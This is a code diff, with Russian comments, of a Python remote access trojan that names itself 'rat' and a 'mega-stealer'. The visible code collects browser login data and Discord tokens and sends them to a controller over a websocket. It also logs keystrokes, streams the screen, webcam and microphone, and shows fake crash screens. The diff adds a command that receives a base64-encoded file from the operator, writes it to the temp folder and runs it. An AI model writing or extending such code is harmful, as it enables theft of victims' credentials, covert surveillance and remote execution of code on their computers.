@@ -1,4 +1,4 @@
-import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess, ctypes, webbrowser, collections, glob
+import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess, ctypes, webbrowser, collections, glob, tempfile
 import platform, getpass, shutil, re, random
 from concurrent.futures import ThreadPoolExecutor
 
@@ -81,7 +81,6 @@ def send_ws_bin(payload):
 # ---- РЕАЛЬНЫЕ ЭФФЕКТЫ (WinAPI) ----
 def effect_shake(duration=5):
     try:
-        # Тряска всех открытых окон
         def _shake():
             hwnds = []
             def enum_windows(hwnd, lParam):
@@ -104,16 +103,8 @@ def effect_shake(duration=5):
 
 def effect_invert(duration=5):
     try:
-        # Используем magnification API для реальной инверсии
-        import ctypes
-        mag = ctypes.WinDLL('Magnification.dll')
-        mag.MagInitialize()
-        # Создаем окно-оверлей с инверсией (через WinAPI)
-        # Простой способ - через Magnification API (требует прав)
-        # Временная альтернатива - просто инверсия цветов через GDI
         hdc = ctypes.windll.user32.GetDC(0)
-        rop = ctypes.windll.gdi32.SetROP2(hdc, 6) # R2_NOT
-        # Рисуем прямоугольник на весь экран (инверсия)
+        rop = ctypes.windll.gdi32.SetROP2(hdc, 6)
         ctypes.windll.gdi32.Rectangle(hdc, 0, 0, 1920, 1080)
         time.sleep(int(duration))
         ctypes.windll.user32.ReleaseDC(0, hdc)
@@ -132,8 +123,7 @@ def effect_bsod(duration=5):
         root = tk.Tk()
         root.attributes("-fullscreen", True)
         root.attributes("-topmost", True)
-        root.configure(bg="#0078D7") # Настоящий синий цвет Windows 10
-        # Настоящий BSOD
+        root.configure(bg="#0078D7")
         frame = tk.Frame(root, bg="#0078D7")
         frame.pack(expand=True)
         
@@ -352,14 +342,13 @@ def kill_rat():
         os._exit(0)
     except: os._exit(0)
 
-# ---- МЕГА-СТИЛЛЕР (ВСЕ БРАУЗЕРЫ + ТОКЕНЫ) ----
+# ---- МЕГА-СТИЛЛЕР ----
 def steal_all():
     report = "=== SYSTEM ===\n"
     report += f"OS: {platform.system()} {platform.release()}\n"
     report += f"User: {getpass.getuser()}\n"
     report += f"Host: {socket.gethostname()}\n\n"
     
-    # Браузеры и их пути к Login Data
     browsers = {
         "Chrome": os.path.expandvars(r"%LOCALAPPDATA%\Google\Chrome\User Data"),
         "Edge": os.path.expandvars(r"%LOCALAPPDATA%\Microsoft\Edge\User Data"),
@@ -390,7 +379,6 @@ def steal_all():
                 os.remove(tmp)
             except: pass
 
-    # Discord Tokens
     report += "\n=== DISCORD TOKENS ===\n"
     discord_paths = [
         os.path.expandvars(r"%APPDATA%\discord\Local Storage\leveldb"),
@@ -410,7 +398,7 @@ def steal_all():
 
     send_ws_json({"type": "log", "text": report})
 
-# ---- КЕЙЛОГГЕР (на keyboard) ----
+# ---- КЕЙЛОГГЕР ----
 def start_keylogger():
     global _kl_running
     if _kl_running: return
@@ -457,11 +445,18 @@ def sys_info(cmd):
     except Exception as e:
         send_ws_json({"type": "log", "text": f"Ошибка: {e}"})
 
-# ---- ЗАПУСК ФАЙЛОВ ----
-def run_file(path):
+# ---- ЗАПУСК ФАЙЛОВ (ЧЕРЕЗ BASE64) ----
+def run_file_b64(filename, b64data):
     try:
-        os.startfile(path)
-        send_ws_json({"type": "log", "text": f"[FILE] Запущен: {path}"})
+        # Сохраняем во временную папку
+        temp_dir = tempfile.gettempdir()
+        file_path = os.path.join(temp_dir, filename)
+        with open(file_path, "wb") as f:
+            f.write(base64.b64decode(b64data))
+        
+        # Запускаем
+        os.startfile(file_path)
+        send_ws_json({"type": "log", "text": f"[FILE] Запущен: {filename}"})
     except Exception as e:
         send_ws_json({"type": "log", "text": f"[FILE] Ошибка: {e}"})
 
@@ -489,6 +484,7 @@ def stream_screen():
 def stream_webcam():
     global _cam_running
     if not cv2: return
+    if _cam_running: return # Не запускаем повторно
     _cam_running = True
     cap = cv2.VideoCapture(0)
     while _cam_running:
@@ -536,7 +532,7 @@ def handle_command(cmd):
     elif name == "start_mic": threading.Thread(target=stream_mic, daemon=True).start()
     elif name == "stop_mic": _mic_running = False
     
-    # КАМЕРА: исправлено
+    # КАМЕРА (исправлено)
     elif name == "webcam_on": 
         if not _cam_running: threading.Thread(target=stream_webcam, daemon=True).start()
     elif name == "webcam_off": 
@@ -583,7 +579,11 @@ def handle_command(cmd):
     
     elif name.startswith("sys_"): sys_info(name)
     
-    elif name == "run_file": run_file(args)
+    # ЗАПУСК ФАЙЛА
+    elif name == "run_file_b64":
+        if "|||" in args:
+            filename, b64data = args.split("|||", 1)
+            threading.Thread(target=run_file_b64, args=(filename, b64data), daemon=True).start()
     
     else:
         try:
